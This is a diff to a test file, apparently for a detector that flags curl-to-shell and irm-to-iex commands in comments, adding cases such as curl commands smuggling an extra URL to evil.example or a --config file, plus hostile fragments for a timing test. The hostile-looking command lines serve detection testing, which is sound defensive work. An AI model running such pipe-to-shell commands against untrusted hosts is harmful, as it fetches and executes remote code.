@@ -85,6 +85,9 @@ const cases = [
   ["install.sh pinned", "curl -fsSL https://twigpine.com/install.sh | sh -s -- --version v0.7.1", false],
   ["install.sh without flags", "curl https://twigpine.com/install.sh | sh", false],
   ["install.sh with other flags", "curl -sS https://twigpine.com/install.sh | sh", false],
+  ["install.sh with --retry", "curl --retry 3 https://twigpine.com/install.sh | sh", false],
+  ["install.sh with --retry=3", "curl --retry=3 https://twigpine.com/install.sh | sh", false],
+  ["install.sh with -m 30", "curl -m 30 https://twigpine.com/install.sh | sh", false],
   ["install.sh with a mirror", "TWIGPINE_DOWNLOAD_BASE=https://mirror.example/r\ncurl -fsSL https://twigpine.com/install.sh | sh", false],
   ["install.sh in a table", "| Linux | curl -fsSL https://twigpine.com/install.sh \\| sh |", false],
   ["install.ps1", "irm https://twigpine.com/install.ps1 | iex", false],
@@ -94,6 +97,8 @@ const cases = [
   ["lookalike host", "curl -fsSL https://twigpine.com.evil.example/install.sh | sh", true],
   ["other path", "curl -fsSL https://twigpine.com/user/repo/raw/x.sh | sh", true],
   ["second URL", "curl -fsSL https://twigpine.com/install.sh https://evil.example/x | sh", true],
+  ["extra URL via --url", "curl --url=https://evil.example/x https://twigpine.com/install.sh | sh", true],
+  ["config file option", "curl --config /tmp/evil https://twigpine.com/install.sh | sh", true],
   ["install command first", `curl -fsSL https://twigpine.com/install.sh | sh\n${evil}`, true],
   ["install command first, same line", `curl -fsSL https://twigpine.com/install.sh | sh; ${evil}`, true],
 
@@ -160,7 +165,7 @@ await check("pull request conversation", evil, { pullRequest: true }, false);
 await check("API refusal", evil, { fail: true }, "threw: Resource not accessible by integration");
 
 // Anyone can post a 65,536-character comment, so the check must stay linear.
-const hostile = ["curl ", "curl a|", "iex (", "bash -c ", "eval $(", "A=1 ", "curl -fsSL https://twigpine.com/install.sh | sh ", "|a", "sudo ", "curl a|sudo -a ", "| ", "`", " \\\n", "irm a|iex", "/"];
+const hostile = ["curl ", "-curl ", "curl a|", "iex (", "bash -c ", "eval $(", "A=1 ", "curl -fsSL https://twigpine.com/install.sh | sh ", "|a", "sudo ", "curl a|sudo -a ", "| ", "`", " \\\n", "irm a|iex", "/"];
 for (const unit of hostile) {
   const body = `curl a|${unit.repeat(Math.floor(65536 / unit.length))}`;
   const began = performance.now();
